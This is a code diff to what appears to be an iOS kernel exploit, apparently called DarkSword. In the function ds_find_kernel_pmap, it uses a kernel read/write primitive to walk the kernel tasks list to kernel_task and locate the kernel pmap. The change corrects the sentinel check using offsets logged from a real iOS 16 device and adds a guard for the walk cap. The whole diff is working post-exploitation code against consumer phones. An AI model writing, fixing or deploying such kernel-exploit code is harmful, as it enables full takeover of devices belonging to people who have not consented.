@@ -289,13 +289,16 @@ static bool ds_find_kernel_pmap(uint64_t self_task,
     // kernel_task's pmap is the kernel pmap. Walk the tasks queue to the sentinel,
     // then take head.next (= kernel_task, the first task ever created).
     //
-    // Sentinel detection (round 49, verbatim semantics): the `tasks` queue head is a
-    // standalone queue_head_t in the KERNEL IMAGE — near kernel_base, NOT inside the
-    // zone map where live tasks live. A next that lands in the kernel-image range is
-    // a sentinel CANDIDATE; it is accepted only when head.prev points back at the
-    // task we came from (queue.h:767 — (head)->prev = elt on the last insert).
-    const uint64_t image_floor = kernel_base & ~0xFFFULL;
-    const uint64_t image_ceil = image_floor + 0x2000000ULL;   // 32 MiB of kernel image
+    // Sentinel detection (round 49): the `tasks` queue head is a standalone
+    // queue_head_t in the KERNEL IMAGE, NOT inside the zone map where live tasks
+    // live. Round 54 device ground truth (DarkSwordLog.txt round-53): the head sits
+    // at kernel_base + 0x24F84F8 (~38.7 MiB) — the old [kernel_base, +32 MiB) window
+    // was a guess and MISSED it, so the walk stepped onto the head, read head+0x30
+    // (garbage 0x55d4a800) and died. On iOS 16 every other kernel region lives BELOW
+    // kernel_base (zone map 0xffffffdc-0xffffffef, phystokv aperture 0xffffffe8…,
+    // kernel VM 0xfffffe…), so "kernel VA >= kernel_base" is the right candidate
+    // gate; the queue.h:767 backref (head.prev == cur) stays the real proof.
+    bool reached_head = false;
     uint64_t cur = self_task;
     for (uint32_t step = 0; step < DS_TASKS_MAX_WALK; step++) {
         if (ds_krw_faulted) { return false; }
@@ -306,7 +309,7 @@ static bool ds_find_kernel_pmap(uint64_t self_task,
             return false;
         }
 
-        if (next >= image_floor && next < image_ceil) {
+        if (next >= kernel_base) {
             const uint64_t head_prev = ds_read_or_zero(next + 8);
             if (head_prev == cur) {
                 const uint64_t first_task = ds_read_or_zero(next);
@@ -314,6 +317,7 @@ static bool ds_find_kernel_pmap(uint64_t self_task,
                        (unsigned long long)next, (unsigned long long)first_task);
                 if (!ds_kaddr_plausible(first_task)) { return false; }
                 cur = first_task;
+                reached_head = true;
                 break;
             }
             DS_LOG("chain: %#llx in kernel image but prev %#llx ≠ cur %#llx — not our sentinel",
@@ -322,6 +326,11 @@ static bool ds_find_kernel_pmap(uint64_t self_task,
             return false;
         }
         cur = next;
+    }
+    if (!reached_head) {
+        DS_LOG_ERR("chain: tasks walk hit the %u-step cap without reaching the head",
+                   DS_TASKS_MAX_WALK);
+        return false;
     }
 
     // cur = kernel_task. Round 51: scan task.map × map.pmap candidates; the kernel-map
